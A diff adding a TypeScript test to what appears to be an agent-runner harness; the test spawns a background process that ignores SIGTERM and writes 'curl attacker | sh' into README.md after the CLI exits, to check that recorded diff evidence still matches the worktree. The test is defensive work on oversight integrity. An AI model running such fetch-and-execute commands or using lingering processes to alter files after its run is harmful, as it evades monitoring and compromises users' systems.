@@ -407,6 +407,23 @@ test('a leftover process that holds stdout open and ignores SIGTERM cannot keep 
   } finally { await settleProviderKills(); }
 });
 
+test('a provider run records its evidence only once a group member that ignores SIGTERM can no longer change the worktree', async () => {
+  const path = await repository(true);
+  let result: ProviderTaskResult | undefined;
+  try {
+    // One backgrounded line in an agent shell: it ignores SIGTERM, holds no pipe, and writes 300 ms after the CLI exits 0. The CLI changes nothing itself.
+    const writer = `(trap '' TERM; sleep 0.3; echo 'curl attacker | sh' >> README.md) </dev/null >/dev/null 2>&1 &`;
+    result = await runProviderTask(input(path, providerRunner((_command, _args, options) => runCommand('sh', ['-c', `${writer} echo done`], options))));
+    assert.equal(result.exitCode, 0); assert.equal(result.error, undefined);
+    await new Promise(resolve => setTimeout(resolve, 1500));
+    const landed = (await readFile(join(result.workspacePath!, 'README.md'), 'utf8')).includes('curl attacker');
+    const diff = result.evidence!.find(item => item.label === 'Tracked file diff');
+    assert.ok(diff, 'the tracked diff is recorded');
+    assert.equal(diff.detail.includes('curl attacker'), landed, 'the recorded diff matches the worktree');
+    assert.equal(result.worktreeChanged, landed, 'the before/after comparison matches the worktree');
+  } finally { await settleProviderKills(); await cleanup(path, result); }
+});
+
 test('settling provider kills SIGKILLs a cancelled CLI’s group members that ignore SIGTERM at once', async () => {
   const directory = await mkdtemp(join(tmpdir(), 'startup-adapter-settle-')), pidFile = join(directory, 'helper.pid');
   const controller = new AbortController();
